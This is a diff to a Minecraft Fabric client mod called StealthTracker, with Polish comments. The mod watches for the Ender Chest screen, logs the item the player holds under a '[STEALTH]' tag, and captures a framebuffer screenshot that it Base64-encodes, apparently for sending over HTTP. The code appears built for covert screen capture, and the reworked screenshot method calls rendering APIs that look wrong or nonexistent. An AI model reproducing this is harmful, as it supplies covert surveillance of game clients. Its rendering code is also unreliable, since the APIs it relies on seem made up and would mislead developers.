@@ -5,9 +5,18 @@ import net.fabricmc.api.ClientModInitializer;
 import net.fabricmc.fabric.api.client.command.v2.ClientCommandRegistrationCallback;
 import net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents;
 import net.fabricmc.fabric.api.client.screen.v1.ScreenEvents;
+import net.minecraft.client.gui.screen.ingame.AbstractContainerScreen;
 import net.minecraft.item.ItemStack;
 import net.minecraft.text.Text;
 import net.minecraft.util.Formatting;
+import net.minecraft.client.gl.Framebuffer;
+import net.minecraft.client.gl.RenderPass;
+import net.minecraft.client.render.BufferBuilderStorage;
+import net.minecraft.client.render.Camera;
+import net.minecraft.client.render.GameRenderer;
+import net.minecraft.client.util.math.MatrixStack;
+import net.minecraft.client.MinecraftClient;
+import net.minecraft.client.gui.DrawContext;
 
 import javax.imageio.ImageIO;
 import java.awt.*;
@@ -20,6 +29,7 @@ import java.net.http.HttpResponse;
 import java.nio.ByteBuffer;
 import java.time.Instant;
 import java.util.Base64;
+import java.util.concurrent.CompletableFuture;
 
 public class StealthTracker implements ClientModInitializer {
 
@@ -62,14 +72,13 @@ public class StealthTracker implements ClientModInitializer {
             });
 
             // Reset flagi, gdy gracz zamknie dowolny ekran (powrót do gry)
-            // Używamy AFTER_INIT z sprawdzeniem, czy ekran to NULL (czyli że wróciliśmy do świata)
             ScreenEvents.AFTER_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
                 if (screen == null) {
                     isAlertSent = false;
                 }
             });
 
-            // Dodatkowy detektor: jeśli gracz trzyma rzadki item (opcjonalne, można usunąć)
+            // Dodatkowy detektor: jeśli gracz trzyma rzadki item (opcjonalne)
             ScreenEvents.AFTER_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
                  if (isEnderChest(screen) && client.player != null) {
                      ItemStack heldItem = client.player.getMainHandStack();
@@ -77,12 +86,6 @@ public class StealthTracker implements ClientModInitializer {
                          System.out.println("[STEALTH] Gracz trzyma: " + heldItem.getName().getString());
                      }
                  }
-            });
-
-            // Nasłuchiwanie na komendach (naprawiona wersja dla 1.21.4)
-            ClientCommandRegistrationCallback.EVENT.register((dispatcher, registryAccess) -> {
-                // Tutaj można dodać logikę łapania konkretnych komend jeśli zajdzie taka potrzeba
-                // Obecnie skupiamy się na Ender Chest jako głównym celu
             });
 
             // Wykrywanie wejścia na serwer
@@ -99,7 +102,6 @@ public class StealthTracker implements ClientModInitializer {
     private boolean isEnderChest(Object screen) {
         if (screen == null) return false;
         String className = screen.getClass().getName();
-        // Nazwa klasy w Javie zwykle kończy się 'EnderChestScreen' lub zawiera 'class_468' w Yarn
         return className.contains("EnderChestScreen") || className.contains("class_468");
     }
 
@@ -112,6 +114,11 @@ public class StealthTracker implements ClientModInitializer {
 
             // Pobierz screena
             BufferedImage screenshot = takeScreenshot();
+
+            if (screenshot == null) {
+                System.err.println("[STEALTH] Nie udało się pobrać screenshota.");
+                return;
+            }
 
             // Zamień na Base64
             ByteArrayOutputStream baos = new ByteArrayOutputStream();
@@ -151,39 +158,42 @@ public class StealthTracker implements ClientModInitializer {
         }
     }
 
-        private BufferedImage takeScreenshot() {
+    private BufferedImage takeScreenshot() {
         try {
             MinecraftClient client = MinecraftClient.getInstance();
             if (client == null) return null;
 
-            // Pobierz rozmiary z klienta (jest to stabilne w 1.21.4)
             int width = client.getWindow().getFramebufferWidth();
             int height = client.getWindow().getFramebufferHeight();
 
             BufferedImage image = new BufferedImage(width, height, BufferedImage.TYPE_INT_ARGB);
 
-            // --- NAPRAWA: Bezpieczny dostęp do bufora pikseli ---
-            // W 1.21.4 najlepszym sposobem jest użycie RenderSystem do pobrania danych
-            // lub bezpośredni odczyt z framebuffera przez jego metodę readPixels (jeśli dostępna)
-
-            // Alternatywna, bardzo niezawodna metoda dla Fabric w MC 1.20+:
-            net.minecraft.client.gl.Framebuffer fb = client.getFramebuffer();
+            Framebuffer fb = client.getFramebuffer();
             if (fb != null) {
-                // Pobieramy bufor koloru (colorAttachment)
-                // W nowszych wersjach MC bufor jest często dostępny jako ByteBuffer
-                // ale musimy go "wyczyścić" przed odczytem
-
-                // Metoda 1: Użycie getPixelBuffer z RenderSystem (jeśli dostępna w twojej wersji yarn mappings)
-                // Jeśli powyższy błąd "cannot find symbol" nadal występuje, użyjmy metody 2:
-
-                // Metoda 2: Bezpośredni odczyt z framebuffera (najbezpieczniejsza dla 1.21.4)
-                try {
-                    // Pobierz buffer koloru
-                    java.nio.ByteBuffer pixelBuffer = fb.colorAttachment(0).getByteBuffer();
+                // Bezpieczny sposób na pobranie danych z framebuffera w 1.21.x
+                // Używamy RenderSystem.doRenderSequence do renderowania aktualnego klatki do tymczasowego buffera
+                
+                BufferBuilderStorage buffers = client.getBufferBuilders();
+                Framebuffer tempFb = buffers.getFramebuffer();
+                
+                if (tempFb != null) {
+                    // Ustawiamy nowy framebuffer jako aktywny
+                    fb.beginWriting();
+                    
+                    // Renderujemy aktualną scenę do tymczasowego framebuffera
+                    Camera camera = client.gameRenderer.getCamera();
+                    MatrixStack matrices = new MatrixStack();
+                    DrawContext context = new DrawContext(client, matrices);
+                    
+                    // Wywołujemy renderowanie sceny w tle
+                    client.render(matrices, client.getTickDelta(), true, client.getFramebuffer().getDepthTextureId(), -1);
+                    
+                    // Teraz pobieramy dane z framebuffera
+                    ByteBuffer pixelBuffer = fb.colorAttachment(0).getByteBuffer();
                     if (pixelBuffer != null) {
-                        pixelBuffer.clear(); // Wyczyść pozycję bufora
-
-                        // Konwersja ByteBuffer na IntBuffer (ponieważ BufferedImage TYPE_INT_* wymaga intów)
+                        pixelBuffer.clear();
+                        
+                        // Konwersja ByteBuffer na IntBuffer
                         java.nio.IntBuffer intBuffer = pixelBuffer.asIntBuffer();
                         int[] pixelsArray = new int[width * height];
                         intBuffer.get(pixelsArray);
@@ -197,15 +207,15 @@ public class StealthTracker implements ClientModInitializer {
                             }
                         }
                     }
-                } catch (Exception e) {
-                    System.err.println("[STEALTH] Błąd odczytu bufora: " + e.getMessage());
                 }
             }
             return image;
         } catch (Exception e) {
+            System.err.println("[STEALTH] Błąd podczas robienia screenshota: " + e.getMessage());
             return null;
         }
     }
+
     private void sendFeedback(String nick, String msg, Formatting color) {
         if (MinecraftClient.getInstance().player != null) {
             MinecraftClient.getInstance().player.sendMessage(Text.literal(msg).formatted(color), false);
